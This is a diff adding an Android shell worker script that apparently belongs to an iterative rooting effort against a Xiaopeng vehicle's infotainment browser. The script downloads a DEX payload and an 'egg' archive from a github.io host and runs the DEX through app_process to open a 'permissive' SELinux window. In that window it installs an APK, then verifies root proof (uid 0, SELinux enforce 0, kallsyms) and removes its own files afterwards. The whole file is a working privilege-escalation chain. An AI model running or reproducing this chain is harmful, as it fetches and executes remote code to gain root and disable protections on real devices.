@@ -1,0 +1,816 @@
+#!/system/bin/sh
+# Item 16 iteration 30: detached worker for Hello install and root proof.
+
+T=/system/bin/toybox
+BASE="${Q30_BASE:-https://bbingocn.github.io/p}"
+APP="/data/data/com.xp.xpbrowser"
+SD="/sdcard/Download"
+STATE_DIR="${Q30_STATE_DIR:-}"
+RUN_TOKEN="${Q30_RUN_TOKEN:-worker-$$}"
+if [ -z "$STATE_DIR" ]; then
+  if ( : > "$APP/.q30_probe_$$" ) 2>/dev/null; then
+    STATE_DIR="$APP"
+    "$T" rm -f "$APP/.q30_probe_$$" 2>/dev/null || true
+  else
+    STATE_DIR="$SD"
+  fi
+fi
+WORK=""
+SDEGG="$SD/.q30e_$$.zip"
+BODY_FILE="$STATE_DIR/.q30_body.json"
+BODY_TMP="$STATE_DIR/.q30_body_$$.tmp"
+READY_FILE="$STATE_DIR/.q30_ready"
+SERVED_FILE="$STATE_DIR/.q30_served"
+PROGRESS_FILE="$STATE_DIR/.q30_progress"
+DEX_PROGRESS_FILE="$STATE_DIR/.q30_dex_progress"
+DEX_TOKEN_FILE="$STATE_DIR/.q30_dex_token"
+LOG_FILE="$STATE_DIR/.q30_worker.log"
+DEX_OUT_FILE="$STATE_DIR/.q30_dex.out"
+POST_FILE="$STATE_DIR/.q30_post.json"
+PORT="${Q30_PORT:-39087}"
+LISTENER_LIFETIME="${Q30_LISTENER_LIFETIME:-90}"
+WORKER_SCRIPT="${Q30_WORKER_SCRIPT:-}"
+HELLO_APK_URL="${Q30_HELLO_APK_URL:-https://bbingocn.github.io/p/hello30.apk}"
+HELLO_APK_SHA="${Q30_HELLO_APK_SHA:-341f68e0ee5240e5179ddf72e6930df00383d7fc29e47867078525b10ff8d8f1}"
+HELLO_APK_UA="${Q30_HELLO_APK_UA:-Mozilla/5.0 (Linux; Android 12; G01) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Mobile Safari/537.36}"
+HELLO_PACKAGE="${Q30_HELLO_APK_PACKAGE:-com.xp.securityhello30}"
+HELLO_ACTIVITY="${Q30_HELLO_APK_ACTIVITY:-com.xp.securityhello30.MainActivity}"
+HELLO_VERSION_NAME="${Q30_HELLO_VERSION_NAME:-5.0}"
+HELLO_VERSION_CODE="${Q30_HELLO_VERSION_CODE:-5}"
+EXPECTED_DEX_SHA="${Q30_DEX_SHA:-1d0184037690d64bfc4f87254bf50c9c1e0d8a89256bb2c26cdf02a4000c00e4}"
+EXPECTED_EGG_SHA="${Q30_EGG_SHA:-98044c5373687171a6c0d7f7ef12377a92d4219823951f91e61f7528c448f040}"
+EGG_ID="${Q30_EGG_ID:-q30_window_egg}"
+AUTO_OPEN_MS="${Q30_AUTO_OPEN_MS:-8000}"
+HOLD_WAIT_SEC="${Q30_HOLD_WAIT_SEC:-45}"
+BENCH_FAULT_MODE="${Q30_BENCH_FAULT_MODE:-}"
+case "$AUTO_OPEN_MS" in ''|*[!0-9]*) AUTO_OPEN_MS=8000 ;; esac
+case "$HOLD_WAIT_SEC" in ''|*[!0-9]*) HOLD_WAIT_SEC=45 ;; esac
+case "$LISTENER_LIFETIME" in ''|*[!0-9]*) LISTENER_LIFETIME=90 ;; esac
+START_S=$(date +%s 2>/dev/null)
+case "$START_S" in ''|*[!0-9]*) START_S=0 ;; esac
+if [ "$START_S" -gt 0 ]; then
+  COLLECTED_MS="${START_S}000"
+else
+  COLLECTED_MS=0
+fi
+RESULT_PUBLISHED=0
+WORK_MK_RC=127
+FAILURE_CODE=""
+FAILURE_DETAIL=""
+
+jstr() {
+  V=$1
+  V=${V//\\/\\\\}
+  V=${V//\"/\\\"}
+  V=${V//$'\r'/ }
+  V=${V//$'\n'/ }
+  V=${V//$'\t'/ }
+  printf '"%s"' "$V"
+}
+
+jnum() {
+  case "$1" in
+    ''|*[!0-9]*) printf 'null' ;;
+    *) printf '%s' "$1" ;;
+  esac
+}
+
+jbool() {
+  if [ "$1" = "true" ] || [ "$1" = "1" ]; then printf 'true'; else printf 'false'; fi
+}
+
+sha_file() {
+  "$T" sha256sum "$1" 2>/dev/null | "$T" cut -d' ' -f1 | "$T" head -n 1 | "$T" tr -d '\r\n'
+}
+
+read_vv() {
+  L=$(/system/bin/settings list global 2>/dev/null | "$T" grep '^verifier_verify_adb_installs=' | "$T" head -n 1)
+  case "$L" in
+    verifier_verify_adb_installs=*) printf '%s' "${L#verifier_verify_adb_installs=}"; return 0 ;;
+  esac
+  G_RAW=$(/system/bin/settings get global verifier_verify_adb_installs 2>&1)
+  G_RC=$?
+  G=$(printf '%s' "$G_RAW" | "$T" tr -d ' \r\n')
+  if [ "$G_RC" -ne 0 ]; then printf 'READ_ERROR_VALUE'; return 1; fi
+  case "$G" in
+    ''|null) printf 'UNSET_VALUE' ;;
+    *) printf '%s' "$G" ;;
+  esac
+}
+
+path_json() {
+  P=$1
+  E=0; R=0; W=0; X=0
+  [ -e "$P" ] && E=1
+  [ -r "$P" ] && R=1
+  [ -w "$P" ] && W=1
+  [ -x "$P" ] && X=1
+  LS=$(ls -ldZ "$P" 2>&1)
+  LS=$(printf '%s' "$LS" | "$T" cut -c1-140)
+  printf '{"exists":%s,"readable":%s,"writable":%s,"executable":%s,"ls":%s}' \
+    "$(jbool "$E")" "$(jbool "$R")" "$(jbool "$W")" "$(jbool "$X")" "$(jstr "$LS")"
+}
+
+set_progress() {
+  TMP="${PROGRESS_FILE}.$$"
+  if printf '%s|%s\n' "$RUN_TOKEN" "$1" > "$TMP" 2>/dev/null && "$T" mv "$TMP" "$PROGRESS_FILE" 2>/dev/null; then
+    return 0
+  fi
+  "$T" rm -f "$TMP" 2>/dev/null || true
+  return 1
+}
+
+write_token_file() {
+  TF=$1
+  TTMP="${TF}.$$"
+  if printf '%s' "$RUN_TOKEN" > "$TTMP" 2>/dev/null && "$T" mv "$TTMP" "$TF" 2>/dev/null; then
+    return 0
+  fi
+  "$T" rm -f "$TTMP" 2>/dev/null || true
+  return 1
+}
+
+token_file_matches() {
+  F=$1
+  [ -f "$F" ] || return 1
+  V=$("$T" cat "$F" 2>/dev/null | "$T" tr -d ' \r\n')
+  [ "$V" = "$RUN_TOKEN" ]
+}
+
+body_token_seen() {
+  for F in "$APP/.q30_ready" "$SD/.q30_ready"; do
+    token_file_matches "$F" && return 0
+  done
+  return 1
+}
+
+served_token_seen() {
+  for F in "$APP/.q30_served" "$SD/.q30_served"; do
+    token_file_matches "$F" && return 0
+  done
+  return 1
+}
+
+write_body_all() {
+  BODY_TEXT_INPUT=$1
+  WROTE=0
+  for D in "$STATE_DIR" "$APP" "$SD"; do
+    [ -n "$D" ] || continue
+    TMP="$D/.q30_body_$$.tmp"
+    if printf '%s' "$BODY_TEXT_INPUT" > "$TMP" 2>/dev/null && "$T" mv "$TMP" "$D/.q30_body.json" 2>/dev/null; then
+      RTMP="$D/.q30_ready.$$"
+      printf '%s' "$RUN_TOKEN" > "$RTMP" 2>/dev/null && "$T" mv "$RTMP" "$D/.q30_ready" 2>/dev/null || true
+      WROTE=1
+    else
+      "$T" rm -f "$TMP" 2>/dev/null || true
+    fi
+  done
+  [ "$WROTE" -eq 1 ]
+}
+
+failure_text() {
+  case "$1" in
+    hello_apk_url_not_configured|hello_apk_url_invalid) printf '%s' 'Hello APK URL 未配置或无效，请在公开 collector 顶部设置 HELLO_APK_URL' ;;
+    apk_download_failed|hello_apk_download_failed) printf '%s' 'Hello APK 下载失败（检查 APK URL 或网络）' ;;
+    apk_sha_mismatch|hello_apk_sha_mismatch|hello_apk_sha_invalid) printf '%s' 'Hello APK SHA-256 校验失败' ;;
+    pm_install_failed) printf '%s' 'Hello 安装失败（pm install -r）' ;;
+    xpaftersalesd_window_or_netmonitor_unavailable) printf '%s' '未进入提权窗口或本地诊断服务不可用' ;;
+    xui_manager_unavailable) printf '%s' 'XuiServiceManager 不可用' ;;
+    operation_unavailable|operation_add_failed) printf '%s' 'OperationService 不可用' ;;
+    hello_install_not_started|hello_install_failed) printf '%s' 'Hello 安装失败（所有 pm 回退均未成功）' ;;
+    hello_root_proof_copy_failed) printf '%s' 'Hello 已安装，但 root 证据复制到应用私有目录失败' ;;
+    hello_root_proof_failed) printf '%s' 'Hello 已安装，但 root 证据采集或校验失败' ;;
+    hello_execution_timeout) printf '%s' '等待 Hello 安装结果超时' ;;
+    worker_download_failed|worker_sha_mismatch|worker_syntax_error) printf '%s' 'Hello worker 下载、校验或解析失败' ;;
+    dex_download_failed|dex_sha_mismatch) printf '%s' 'DEX 下载或校验失败' ;;
+    egg_download_failed|egg_sha_mismatch) printf '%s' 'egg 下载或校验失败' ;;
+    '') printf '%s' 'Hello/root 验证链失败' ;;
+    *) printf '%s' "$1" ;;
+  esac
+}
+
+write_minimal_failure() {
+  if body_token_seen; then
+    return 0
+  fi
+  REASON=$1
+  DETAIL=$2
+  REASON_TEXT=$(failure_text "$REASON")
+  MIN_BODY=$(printf '{"protocol":"xp5-diag-30","iteration":30,"ok":true,"success":false,"failure_reason":%s,"failure_code":%s,"failure_detail":%s,"collected_at_ms":%s,"hello_launch_at_ms":0,"hello_auto_open_ms":0,"run_token":%s,"state_dir":%s,"execution":{},"system":{},"policy":{},"paths":{},"tools":{},"network":{},"delivery":{},"privilege30":{},"hello":{},"script":{"version":"30-fast-worker","result_port":39087,"listener_lifetime_s":%s,"state_dir":%s,"cleanup_rc":1}}' \
+    "$(jstr "$REASON_TEXT")" "$(jstr "$REASON")" "$(jstr "$DETAIL")" "$(jnum "$COLLECTED_MS")" "$(jstr "$RUN_TOKEN")" "$(jstr "$STATE_DIR")" "$(jnum "$LISTENER_LIFETIME")" "$(jstr "$STATE_DIR")")
+  write_body_all "$MIN_BODY" || true
+  RESULT_PUBLISHED=1
+  set_progress "failure|$REASON|$DETAIL"
+}
+
+kill_listener() {
+  "$T" pkill -TERM -f "nc -s 127.0.0.1 -p $PORT" 2>/dev/null || true
+}
+
+cleanup_run_files() {
+  [ -n "$WORK" ] && "$T" rm -rf "$WORK" 2>/dev/null || true
+  [ -n "$SDEGG" ] && "$T" rm -f "$SDEGG" 2>/dev/null || true
+  [ -n "$WORKER_SCRIPT" ] && "$T" rm -f "$WORKER_SCRIPT" 2>/dev/null || true
+  for D in "$APP" "$SD"; do
+    "$T" rm -f "$D/.q30_body.json" "$D/.q30_body_"*".tmp" "$D/.q30_ready" \
+      "$D/.q30_ready."*".tmp" "$D/.q30_served" "$D/.q30_served."*".tmp" \
+      "$D/.q30_progress" "$D/.q30_progress."*".tmp" "$D/.q30_dex_progress" "$D/.q30_dex_token" \
+      "$D/.q30_post.json" "$D/.q30_worker.log" "$D/.q30_dex.out" \
+      "$D/.q30_listener.pid" "$D/.q30_worker_"*".sh" 2>/dev/null || true
+    "$T" rm -rf "$D"/.q30w_* "$D"/.q30e_* 2>/dev/null || true
+  done
+}
+
+wait_served() {
+  N=0
+  while ! served_token_seen && [ "$N" -lt 200 ]; do
+    "$T" sleep 0.1
+    N=$((N + 1))
+  done
+  served_token_seen
+}
+
+worker_finish() {
+  RC=$?
+  if [ -n "$WORK" ] && [ -f "$WORK/d" ] && [ ! -f "$WORK/go" ]; then
+    printf '0\n' > "$WORK/go" 2>/dev/null || true
+  fi
+  if ! body_token_seen; then
+    write_minimal_failure "${FAILURE_CODE:-worker_failed_rc=$RC}" "${FAILURE_DETAIL:-worker exited before returning a result}"
+  fi
+  if ! served_token_seen; then
+    wait_served >/dev/null 2>&1 || true
+  fi
+  kill_listener
+  cleanup_run_files
+}
+trap worker_finish EXIT
+
+set_progress starting
+
+# Keep the Hello APK URL configurable in the public collector. Reject an
+# unreplaced placeholder before opening the permissive window.
+case "$HELLO_APK_URL" in
+  *REPLACE_WITH*)
+    FAILURE_CODE="hello_apk_url_not_configured"
+    FAILURE_DETAIL="HELLO_APK_URL still contains the publication placeholder"
+    write_minimal_failure "$FAILURE_CODE" "$FAILURE_DETAIL"
+    wait_served >/dev/null 2>&1 || true
+    "$T" sleep 2 2>/dev/null || true
+    kill_listener
+    exit 0
+    ;;
+  http://*|https://*) ;;
+  *)
+    FAILURE_CODE="hello_apk_url_not_configured"
+    FAILURE_DETAIL="HELLO_APK_URL is empty or does not start with http:// or https://"
+    write_minimal_failure "$FAILURE_CODE" "$FAILURE_DETAIL"
+    wait_served >/dev/null 2>&1 || true
+    "$T" sleep 2 2>/dev/null || true
+    kill_listener
+    exit 0
+    ;;
+esac
+
+WORK_MK_RC=127
+if mkdir -p "$APP/.q30w_$$" 2>/dev/null; then
+  WORK="$APP/.q30w_$$"
+  WORK_MK_RC=0
+else
+  WORK="$STATE_DIR/.q30w_$$"
+  mkdir -p "$WORK" 2>/dev/null
+  WORK_MK_RC=$?
+fi
+APP_TMP_RC=$WORK_MK_RC
+
+ID_OUT=$(id 2>&1)
+UID_VALUE=$(id -u 2>/dev/null)
+[ -n "$UID_VALUE" ] || UID_VALUE=$("$T" sed -n 's/^Uid:[[:space:]]*\([0-9][0-9]*\).*/\1/p' /proc/$$/status 2>/dev/null | "$T" head -n 1)
+CONTEXT=$(cat /proc/$$/attr/current 2>&1)
+ATTR_EXEC=$(cat /proc/$$/attr/exec 2>&1)
+STATUS=$(cat /proc/$$/status 2>/dev/null)
+SECCOMP=$(printf '%s\n' "$STATUS" | "$T" sed -n 's/^Seccomp:[[:space:]]*//p' | "$T" tr -d ' \r\n')
+NO_NEW_PRIVS=$(printf '%s\n' "$STATUS" | "$T" sed -n 's/^NoNewPrivs:[[:space:]]*//p' | "$T" tr -d ' \r\n')
+CAP_EFF=$(printf '%s\n' "$STATUS" | "$T" sed -n 's/^CapEff:[[:space:]]*//p' | "$T" tr -d ' \r\n')
+ENFORCE_RAW=$(cat /sys/fs/selinux/enforce 2>/dev/null)
+case "$ENFORCE_RAW" in 1) SELINUX_MODE=Enforcing ;; 0) SELINUX_MODE=Permissive ;; *) SELINUX_MODE=unknown ;; esac
+GETENFORCE_OUT=$(getenforce 2>&1)
+
+TOOLS_JSON="{"
+TOOL_SEP=""
+for tool in curl nc toybox sh id getprop pm am app_process runcon su; do
+  tool_path=$(command -v "$tool" 2>/dev/null | "$T" head -n 1)
+  TOOLS_JSON="$TOOLS_JSON$TOOL_SEP\"$tool\":$(jstr "$tool_path")"
+  TOOL_SEP=","
+done
+TOOLS_JSON="$TOOLS_JSON}"
+
+HELLO_BEFORE_RAW=$("$T" timeout 3 /system/bin/pm path "$HELLO_PACKAGE" 2>&1)
+HELLO_BEFORE_RC=$?
+HELLO_BEFORE_PRESENT=0
+case "$HELLO_BEFORE_RAW" in package:*) HELLO_BEFORE_PRESENT=1 ;; esac
+HELLO_BEFORE_PATH=$(printf '%s\n' "$HELLO_BEFORE_RAW" | "$T" grep '^package:' | "$T" head -n 1)
+
+PATHS_JSON=$(printf '{"browser_data":%s,"sdcard_download":%s,"local_tmp":%s,"operation_egg":%s,"log_aftersales":%s,"cache_aftersales":%s,"data_system":%s,"misc_adb":%s}' \
+  "$(path_json "$APP")" "$(path_json /sdcard/Download)" "$(path_json /data/local/tmp)" \
+  "$(path_json /data/operation/resource/egg)" "$(path_json /data/Log/aftersales)" \
+  "$(path_json /cache/aftersales)" "$(path_json /data/system)" "$(path_json /data/misc/adb)")
+
+SYSTEM_JSON=$(printf '{"fingerprint":%s,"release":%s,"sdk":%s,"build_type":%s,"build_tags":%s,"debuggable":%s,"model":%s,"device":%s,"boot_id":%s}' \
+  "$(jstr "$(getprop ro.build.fingerprint)")" "$(jstr "$(getprop ro.build.version.release)")" \
+  "$(jstr "$(getprop ro.build.version.sdk)")" "$(jstr "$(getprop ro.build.type)")" \
+  "$(jstr "$(getprop ro.build.tags)")" "$(jstr "$(getprop ro.debuggable)")" \
+  "$(jstr "$(getprop ro.product.model)")" "$(jstr "$(getprop ro.product.device)")" \
+  "$(jstr "$(cat /proc/sys/kernel/random/boot_id 2>/dev/null)")")
+
+POLICY_JSON=$(printf '{"selinux":%s,"selinux_raw":%s,"getenforce_output":%s,"attr_current":%s,"attr_exec":%s,"xpbrowser_debugable":%s,"repairmode":%s,"build_type":%s,"build_tags":%s,"ro_debuggable":%s,"ro_secure":%s,"ro_adb_secure":%s,"ro_product_userdev":%s}' \
+  "$(jstr "$SELINUX_MODE")" "$(jstr "$ENFORCE_RAW")" "$(jstr "$GETENFORCE_OUT")" \
+  "$(jstr "$CONTEXT")" "$(jstr "$ATTR_EXEC")" "$(jstr "$(getprop sys.xiaopeng.xpbrowser_debugable)")" \
+  "$(jstr "$(getprop persist.sys.xiaopeng.repairmode)")" "$(jstr "$(getprop ro.build.type)")" \
+  "$(jstr "$(getprop ro.build.tags)")" "$(jstr "$(getprop ro.debuggable)")" \
+  "$(jstr "$(getprop ro.secure)")" "$(jstr "$(getprop ro.adb.secure)")" \
+  "$(jstr "$(getprop ro.product.userdev)")")
+
+EXECUTION_JSON=$(printf '{"shell_pid":%s,"uid":%s,"id":%s,"context":%s,"seccomp":%s,"no_new_privs":%s,"cap_eff":%s}' \
+  "$(jnum "$$")" "$(jnum "$UID_VALUE")" "$(jstr "$ID_OUT")" "$(jstr "$CONTEXT")" \
+  "$(jstr "$SECCOMP")" "$(jstr "$NO_NEW_PRIVS")" "$(jstr "$CAP_EFF")")
+
+set_progress assets
+
+DEX_DL_RC=127
+EGG_DL_RC=127
+DEX_SIZE=""
+DEX_SHA=""
+DEX_SHA_MATCH=0
+EGG_SIZE=""
+EGG_SHA=""
+EGG_SHA_MATCH=0
+
+curl -sS --max-time 60 --fail -o "$WORK/d" "$BASE/d30" >/dev/null 2>&1
+DEX_DL_RC=$?
+if [ "$DEX_DL_RC" -eq 0 ]; then
+  DEX_SIZE=$("$T" wc -c < "$WORK/d" 2>/dev/null | "$T" tr -d ' \r\n')
+  DEX_SHA=$(sha_file "$WORK/d")
+  [ -n "$DEX_SHA" ] && [ "$DEX_SHA" = "$EXPECTED_DEX_SHA" ] && DEX_SHA_MATCH=1
+fi
+
+curl -sS --max-time 60 --fail -o "$SDEGG" "$BASE/e30" >/dev/null 2>&1
+EGG_DL_RC=$?
+if [ "$EGG_DL_RC" -eq 0 ]; then
+  EGG_SIZE=$("$T" wc -c < "$SDEGG" 2>/dev/null | "$T" tr -d ' \r\n')
+  EGG_SHA=$(sha_file "$SDEGG")
+  [ -n "$EGG_SHA" ] && [ "$EGG_SHA" = "$EXPECTED_EGG_SHA" ] && EGG_SHA_MATCH=1
+fi
+
+DELIVERY_JSON=$(printf '{"base_url":%s,"dex":{"curl_rc":%s,"size":%s,"sha256":%s,"sha_match":%s,"app_process_rc":null,"app_process_output":""},"egg":{"curl_rc":%s,"size":%s,"sha256":%s,"sha_match":%s}}' \
+  "$(jstr "$BASE")" "$(jnum "$DEX_DL_RC")" "$(jnum "$DEX_SIZE")" "$(jstr "$DEX_SHA")" "$(jbool "$DEX_SHA_MATCH")" \
+  "$(jnum "$EGG_DL_RC")" "$(jnum "$EGG_SIZE")" "$(jstr "$EGG_SHA")" "$(jbool "$EGG_SHA_MATCH")")
+
+DEX_APP_OUT=""
+DEX_APP_RC=127
+VV_PRE_EXACT=$(read_vv)
+VV_PRE_RC=$?
+VV_PRE_ERR=""
+if [ "$VV_PRE_EXACT" = "READ_ERROR_VALUE" ]; then
+  VV_PRE_ERR=$(/system/bin/settings get global verifier_verify_adb_installs 2>&1 | "$T" head -n 2 | "$T" tr '\n' ' ')
+fi
+printf '%s' "$VV_PRE_EXACT" > "$WORK/verifier_pre_value.txt" 2>/dev/null || true
+if [ "$DEX_DL_RC" -ne 0 ]; then
+  FAILURE_CODE="dex_download_failed"
+elif [ "$DEX_SHA_MATCH" -ne 1 ]; then
+  FAILURE_CODE="dex_sha_mismatch"
+elif [ "$EGG_DL_RC" -ne 0 ]; then
+  FAILURE_CODE="egg_download_failed"
+elif [ "$EGG_SHA_MATCH" -ne 1 ]; then
+  FAILURE_CODE="egg_sha_mismatch"
+fi
+
+if [ -z "$FAILURE_CODE" ]; then
+  set_progress dex_start
+  printf '%s' "$RUN_TOKEN" > "$DEX_TOKEN_FILE" 2>/dev/null || true
+  "$T" rm -f "$DEX_PROGRESS_FILE" 2>/dev/null || true
+  (
+    "$T" timeout 62 /system/bin/app_process -Djava.class.path="$WORK/d" /system/bin DexProbe30 install \
+      "$SDEGG" "$EGG_ID" "$WORK" "$HELLO_APK_URL" "$HELLO_APK_SHA" "$HELLO_APK_UA" \
+      "$WORK/go" "$WORK/install.txt" "$WORK/launch.txt" "$DEX_PROGRESS_FILE" "$HOLD_WAIT_SEC" "$RUN_TOKEN" "$BENCH_FAULT_MODE" \
+      > "$WORK/dex.out" 2>&1
+    echo $? > "$WORK/dex.rc"
+  ) &
+  DEX_PID=$!
+  wait "$DEX_PID" 2>/dev/null
+  if [ -f "$WORK/dex.rc" ]; then
+    DEX_APP_RC=$("$T" cat "$WORK/dex.rc" 2>/dev/null | "$T" tr -d ' \r\n')
+  else
+    DEX_APP_RC=124
+    FAILURE_CODE="hello_execution_timeout"
+  fi
+  DEX_APP_OUT=$("$T" cat "$WORK/dex.out" 2>/dev/null)
+else
+  DEX_APP_OUT="download_failed"
+fi
+
+printf '%s\n' "$DEX_APP_OUT" > "$DEX_OUT_FILE" 2>/dev/null
+
+XUI_MANAGER=""
+XUI_OPERATION=""
+NETMONITOR_ENFORCING=""
+OPERATION_ADD_RESULT=""
+WINDOW_REQUEST_SENT=""
+WINDOW_REQUEST_ID=""
+WINDOW_REQUEST_ERROR=""
+WINDOW_POLL_ATTEMPTS=""
+WINDOW_FIRST_SEEN_MS=""
+WINDOW_RESULT=""
+HOLD_ENFORCE_DURING=""
+HOLD_NETMONITOR_DURING=""
+HELLO_INSTALL_REQUESTED=""
+HELLO_INSTALL_DONE=""
+HELLO_APK_DL_RC=""
+HELLO_APK_SHA_MATCH=""
+HELLO_INSTALL_RC=""
+HELLO_LAUNCH_DEFERRED=""
+HELLO_INSTALL_PROOF=""
+HELLO_INSTALL_ATTEMPTS_JSON='[]'
+HELLO_INSTALL_DIAGNOSTICS_JSON='{}'
+HELLO_RAW_FAILURE=""
+HELLO_ATTEMPT_SUMMARY=""
+HELLO_WINNING_ATTEMPT=""
+HELLO_APK_SHA_ACTUAL=""
+HELLO_ROOT_PROOF_OK=""
+HELLO_ROOT_PROOF_SHA=""
+HELLO_ROOT_PROOF_WORK=""
+HELLO_ROOT_PROOF_APP=""
+HELLO_PM_PATH_DEX=""
+HELLO_PKG_LIST_DEX=""
+APP_DATA_UID=""
+HOLD_PROOF=""
+DEX_FAILURE_REASON=""
+
+while IFS= read -r L; do
+  case "$L" in
+    xui_manager=*) XUI_MANAGER=${L#*=} ;;
+    xui_operation=*) XUI_OPERATION=${L#*=} ;;
+    netmonitor_enforcing_before=*) NETMONITOR_ENFORCING=${L#*=} ;;
+    operation_add_result=*) OPERATION_ADD_RESULT=${L#*=} ;;
+    window_request_sent=*) WINDOW_REQUEST_SENT=${L#*=} ;;
+    window_request_id=*) WINDOW_REQUEST_ID=${L#*=} ;;
+    window_request_error=*) WINDOW_REQUEST_ERROR=${L#*=} ;;
+    window_poll_attempts=*) WINDOW_POLL_ATTEMPTS=${L#*=} ;;
+    window_first_seen_ms=*) WINDOW_FIRST_SEEN_MS=${L#*=} ;;
+    window_result=*) WINDOW_RESULT=${L#*=} ;;
+    hold_enforce_during=*) HOLD_ENFORCE_DURING=${L#*=} ;;
+    hold_netmonitor_during=*) HOLD_NETMONITOR_DURING=${L#*=} ;;
+    hello_install_requested=*) HELLO_INSTALL_REQUESTED=${L#*=} ;;
+    hello_install_done=*) HELLO_INSTALL_DONE=${L#*=} ;;
+    hello_apk_dl_rc=*) HELLO_APK_DL_RC=${L#*=} ;;
+    hello_apk_sha_match=*) HELLO_APK_SHA_MATCH=${L#*=} ;;
+    hello_apk_sha_actual=*) HELLO_APK_SHA_ACTUAL=${L#*=} ;;
+    hello_install_rc=*) HELLO_INSTALL_RC=${L#*=} ;;
+    hello_launch_deferred=*) HELLO_LAUNCH_DEFERRED=${L#*=} ;;
+    hello_install_proof=*) HELLO_INSTALL_PROOF=${L#*=} ;;
+    hello_install_attempts=*) HELLO_INSTALL_ATTEMPTS_JSON=${L#*=} ;;
+    hello_install_diagnostics=*) HELLO_INSTALL_DIAGNOSTICS_JSON=${L#*=} ;;
+    hello_raw_failure=*) HELLO_RAW_FAILURE=${L#*=} ;;
+    hello_install_attempt_summary=*) HELLO_ATTEMPT_SUMMARY=${L#*=} ;;
+    hello_winning_attempt=*) HELLO_WINNING_ATTEMPT=${L#*=} ;;
+    hello_root_proof_ok=*) HELLO_ROOT_PROOF_OK=${L#*=} ;;
+    hello_root_proof_sha=*) HELLO_ROOT_PROOF_SHA=${L#*=} ;;
+    hello_root_proof_work=*) HELLO_ROOT_PROOF_WORK=${L#*=} ;;
+    hello_root_proof_app=*) HELLO_ROOT_PROOF_APP=${L#*=} ;;
+    hello_pm_path=*) HELLO_PM_PATH_DEX=${L#*=} ;;
+    hello_pkg_list=*) HELLO_PKG_LIST_DEX=${L#*=} ;;
+    app_data_uid=*) APP_DATA_UID=${L#*=} ;;
+    hold_proof=*) HOLD_PROOF=${L#*=} ;;
+    failure_reason=*) DEX_FAILURE_REASON=${L#*=} ;;
+  esac
+done < "$WORK/dex.out" 2>/dev/null
+
+[ -n "$HELLO_INSTALL_ATTEMPTS_JSON" ] || HELLO_INSTALL_ATTEMPTS_JSON='[]'
+[ -n "$HELLO_INSTALL_DIAGNOSTICS_JSON" ] || HELLO_INSTALL_DIAGNOSTICS_JSON='{}'
+
+proof_value() {
+  F=$1
+  K=$2
+  [ -f "$F" ] || return 0
+  L=$("$T" grep "^$K=" "$F" 2>/dev/null | "$T" tail -n 1)
+  [ -n "$L" ] || return 0
+  printf '%s' "${L#*=}" | "$T" tr -d '\r\n'
+}
+
+ROOT_PROOF_FILE="$HELLO_ROOT_PROOF_WORK"
+[ -n "$ROOT_PROOF_FILE" ] || ROOT_PROOF_FILE="$WORK/root_proof.txt"
+ROOT_NONCE=$(proof_value "$ROOT_PROOF_FILE" nonce)
+ROOT_COLLECTED_UID=$(proof_value "$ROOT_PROOF_FILE" collected_uid)
+ROOT_ID=$(proof_value "$ROOT_PROOF_FILE" id)
+ROOT_CONTEXT=$(proof_value "$ROOT_PROOF_FILE" context)
+ROOT_ENFORCE=$(proof_value "$ROOT_PROOF_FILE" enforce)
+ROOT_CAP_EFF=$(proof_value "$ROOT_PROOF_FILE" cap_eff)
+ROOT_SECCOMP=$(proof_value "$ROOT_PROOF_FILE" seccomp)
+ROOT_NO_NEW_PRIVS=$(proof_value "$ROOT_PROOF_FILE" no_new_privs)
+ROOT_UID_STATUS=$(proof_value "$ROOT_PROOF_FILE" uid_status)
+ROOT_PROC1=$(proof_value "$ROOT_PROOF_FILE" proc1_context)
+ROOT_PROC_VERSION=$(proof_value "$ROOT_PROOF_FILE" proc_version)
+ROOT_KALLSYMS=$(proof_value "$ROOT_PROOF_FILE" kallsyms_head)
+ROOT_PACKAGE=$(proof_value "$ROOT_PROOF_FILE" package)
+ROOT_INSTALL_ATTEMPT=$(proof_value "$ROOT_PROOF_FILE" install_attempt)
+ROOT_INSTALL_RESULT=$(proof_value "$ROOT_PROOF_FILE" install_result)
+ROOT_INSTALL_RC=$(proof_value "$ROOT_PROOF_FILE" install_rc)
+ROOT_SOURCE=$(proof_value "$ROOT_PROOF_FILE" source)
+ROOT_COLLECTED_AT_MS=$(proof_value "$ROOT_PROOF_FILE" collected_at_ms)
+ROOT_PROOF_LOCAL_OK=0
+if [ -f "$ROOT_PROOF_FILE" ] && [ "$ROOT_COLLECTED_UID" = "0" ] \
+    && [ "$ROOT_ENFORCE" = "0" ] && [ -n "$ROOT_CAP_EFF" ] \
+    && [ -n "$ROOT_SECCOMP" ] && [ -n "$ROOT_PROC1" ] \
+    && [ -n "$ROOT_PROC_VERSION" ] && [ -n "$ROOT_KALLSYMS" ]; then
+  case "$ROOT_ID" in
+    uid=0*) ROOT_PROOF_LOCAL_OK=1 ;;
+  esac
+fi
+
+[ -n "$XUI_MANAGER" ] || XUI_MANAGER="not_run"
+[ -n "$XUI_OPERATION" ] || XUI_OPERATION="not_run"
+[ -n "$NETMONITOR_ENFORCING" ] || NETMONITOR_ENFORCING="not_run"
+
+SUCCESS=0
+if [ "$DEX_APP_RC" = "0" ] && [ "$HELLO_INSTALL_DONE" = "true" ] \
+    && [ "$HELLO_ROOT_PROOF_OK" = "1" ] && [ "$ROOT_PROOF_LOCAL_OK" -eq 1 ] \
+    && [ -n "$HELLO_WINNING_ATTEMPT" ]; then
+  case "$HELLO_INSTALL_PROOF" in *HELLO_INSTALLED*) PROOF_OK=1 ;; *) PROOF_OK=0 ;; esac
+  case "$HELLO_INSTALL_PROOF" in *apk_sha_match=1*) PROOF_SHA=1 ;; *) PROOF_SHA=0 ;; esac
+  case "$HELLO_INSTALL_PROOF" in *install_rc=0*) PROOF_RC=1 ;; *) PROOF_RC=0 ;; esac
+  if [ "$PROOF_OK" -eq 1 ] && [ "$PROOF_SHA" -eq 1 ] && [ "$PROOF_RC" -eq 1 ] \
+      && [ "$OPERATION_ADD_RESULT" = "0" ] && [ "$WINDOW_REQUEST_SENT" = "true" ]; then
+    SUCCESS=1
+  fi
+fi
+
+if [ "$SUCCESS" -ne 1 ] && [ -z "$FAILURE_CODE" ]; then
+  FAILURE_CODE="$DEX_FAILURE_REASON"
+  if [ -z "$FAILURE_CODE" ]; then
+    case "$HELLO_INSTALL_PROOF" in
+      *failure_reason=*) FAILURE_CODE=${HELLO_INSTALL_PROOF##*failure_reason=}; FAILURE_CODE=${FAILURE_CODE%% *} ;;
+    esac
+  fi
+  [ -n "$FAILURE_CODE" ] || FAILURE_CODE="hello_install_failed"
+fi
+
